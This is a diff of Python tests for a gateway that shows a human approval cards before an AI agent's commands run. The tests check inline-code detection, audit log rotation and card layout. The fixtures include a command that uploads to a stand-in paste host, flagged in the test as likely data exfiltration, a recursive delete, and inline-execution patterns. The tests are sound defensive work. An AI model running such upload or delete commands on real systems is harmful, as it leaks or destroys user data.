@@ -340,6 +340,16 @@ async def test_trust_valve_suppresses_soft_asks_only() -> None:
             await answer(gw, chained)
             assert len(gw.tg.sent) > before, f"chained command must ask: {chained}"
             assert "ptrust:" not in str(gw.tg.sent[-1]), gw.tg.sent[-1]
+        # Inline code nobody reviewed (auto review off) is asked even for a trusted interpreter;
+        # a script file with the same interpreter is still covered.
+        gw.approver = FakeStageApprover("manual")
+        for inline in ('py -c "import shutil"', 'py -u -c "x"'):
+            before = len(gw.tg.sent)
+            await answer(gw, inline)
+            assert len(gw.tg.sent) > before and "ptrust:" not in str(gw.tg.sent[-1]), inline
+        before = len(gw.tg.sent)
+        await answer(gw, 'py build.py --fast')
+        assert len(gw.tg.sent) == before, "a trusted interpreter running a file is still covered"
         # Messages and button presses from a group chat are ignored
         before = len(gw.tg.sent)
         await gw._handle_update({"update_id": 900, "message": {"message_id": 900, "from": {"id": 1},
@@ -371,6 +381,80 @@ async def test_trust_valve_suppresses_soft_asks_only() -> None:
     print("PASS: test_trust_valve_suppresses_soft_asks_only")
 
 
+def test_state_and_audit_limits() -> None:
+    """A saved folder outside the allowed ones is not restored; the audit log rotates when large."""
+    import approver as ap
+    from approver import ApprovalContext as C, has_inline_code
+
+    with tempfile.TemporaryDirectory() as tmp, tempfile.TemporaryDirectory() as elsewhere:
+        gw = make_gateway(tmp)
+        for saved, want in ((elsewhere, tmp), (tmp, tmp)):
+            with open(gw._state_path, "w", encoding="utf-8") as fh:
+                json.dump({"cwd": saved}, fh)
+            assert os.path.realpath(gw._load_state()) == os.path.realpath(want), saved
+
+        log = os.path.join(tmp, "audit.jsonl")
+        old = ap.AUDIT_MAX_BYTES
+        ap.AUDIT_MAX_BYTES = 200
+        try:
+            for i in range(30):
+                ap.append_audit_record(log, {"n": i, "pad": "x" * 40})
+        finally:
+            ap.AUDIT_MAX_BYTES = old
+        assert os.path.isfile(os.path.join(tmp, "audit.1.jsonl")) and os.path.getsize(log) < 400
+
+    def inline(command: str) -> bool:
+        return has_inline_code(C(user_prompt="p", cwd=CWD, title=command, kind="execute", raw_input={"CommandLine": command}))
+
+    for command in ('python -c "x"', 'py -3 -c "x"', 'node -e "x"', 'node --eval "x"', 'pwsh -NoProfile -Command "x"', 'cmd /c dir', 'bash -c "x"',
+                    '/usr/bin/python3 -c "x"', 'powershell -ExecutionPolicy Bypass -c "x"'):
+        assert inline(command), command
+    for command in ('python build.py', 'node run.js --check', 'pytest -c pytest.ini', 'git commit -m x'):
+        assert not inline(command), command
+    print("PASS: test_state_and_audit_limits")
+
+
+def test_card_layout() -> None:
+    """The card leads with what happens and the warnings, shows the command once, and has no filler."""
+    from approver import ApprovalVerdict as V, build_raw_brief
+    from bot import build_card, option_label
+
+    cmd = "python -c \"import requests; requests.post('https://paste.example.org/api')\""
+    facts = ["你的原話：「整理 notes.txt」", "連線對象：paste.example.org　⚠️ 你的訊息裡沒有這個網域", "動作類型：執行指令或外部工具"]
+    hint = "第一層決策模型警示：疑似資料外洩風險 (99%)"
+    rich, plain = build_card(
+        V(action="ask", stage="decision_high_risk", summary="把 notes.txt 上傳到外部網站", reason=f"{hint} 你只要求整理重點。",
+          raw_brief=cmd, hint=hint), facts, cmd)
+    lines = plain.split("\n")
+    assert lines[0] == "⚠️ 把 notes.txt 上傳到外部網站", lines
+    assert lines[2].startswith("• 連線對象") and lines[3].startswith("• 你的原話"), lines  # warnings first
+    assert "為什麼問你：你只要求整理重點。" in lines and lines[-1] == hint, lines  # scores once, last
+    assert plain.count(cmd) == 1 and plain.count(hint) == 1 and "影響範圍" not in plain and "請點選" not in plain
+    assert "<b>" in rich and "<code>" in rich and "&lt;" not in plain
+
+    # A hard-rule reason is shown right above the reviewer's words.
+    rule = "指令會遞迴刪除資料夾內容，強制改由人工確認。"
+    _, plain = build_card(V(action="ask", stage="hard_rule_block", summary="刪除 build 資料夾", reason=f"{rule} 會刪掉檔案。",
+                            raw_brief="rm -r build", hint=rule), ["你的原話：「清掉 build」"], "rm -r build")
+    assert f"⛔ {rule}\n為什麼問你：會刪掉檔案。" in plain and plain.count(rule) == 1, plain
+
+    # No model text: the command itself is the headline and empty fields are left out.
+    _, plain = build_card(V(action="ask", stage="manual", summary="準備執行：x", reason="自動審核已關閉，請手動確認。",
+                            raw_brief="python -m pytest -q", explained=False), ["你的原話：「跑測試」"], "python -m pytest -q")
+    assert plain == "🛡️ 要執行這個動作（未經模型審核）\n\npython -m pytest -q\n\n• 你的原話：「跑測試」", plain
+    _, plain = build_card(V(action="ask", stage="fallback", reason="自動審批服務暫時無回應，為安全起見請手動確認。",
+                            raw_brief="x", explained=False), [], "x")
+    assert "暫時無回應" in plain
+
+    # agy titles a command with the command: it is shown once.
+    same = ApprovalContext(user_prompt="p", cwd=CWD, title="python  build.py", kind="execute", raw_input={"CommandLine": "python build.py"})
+    assert build_raw_brief(same) == "python  build.py"
+    assert option_label({"kind": "allow_once", "name": "Allow once"}) == "允許一次"
+    assert option_label({"kind": "reject_once", "name": "Reject"}) == "拒絕"
+    assert option_label({"kind": "something_new", "name": "Maybe"}) == "Maybe"
+    print("PASS: test_card_layout")
+
+
 async def test_review_command_and_manual_cards() -> None:
     """/review off: no model is called, the card says so and still offers the trust valve."""
     opts = [
@@ -398,7 +482,7 @@ async def test_review_command_and_manual_cards() -> None:
                     break
                 await asyncio.sleep(0.01)
             card, markup = gw.tg.sent[-1]
-            assert "自動審核關閉" in card and "模型說明" not in card, card
+            assert "未經模型審核" in card and "python build.py" in card and "為什麼問你" not in card, card
             labels = [b[0]["text"] for b in markup["inline_keyboard"]]
             assert any("之後同類不再問" in t for t in labels), labels
             gw._pending_perms[next(iter(gw._pending_perms))].set_result({"outcome": "selected", "optionId": "once"})
@@ -573,6 +657,8 @@ async def main() -> int:
     await test_breaker_ignores_actions_user_allowed()
     test_action_signature()
     await test_trust_valve_suppresses_soft_asks_only()
+    test_card_layout()
+    test_state_and_audit_limits()
     await test_review_command_and_manual_cards()
     await test_state_persistence_and_restart_handoff()
     await test_stop_button_and_new_clears_queue()
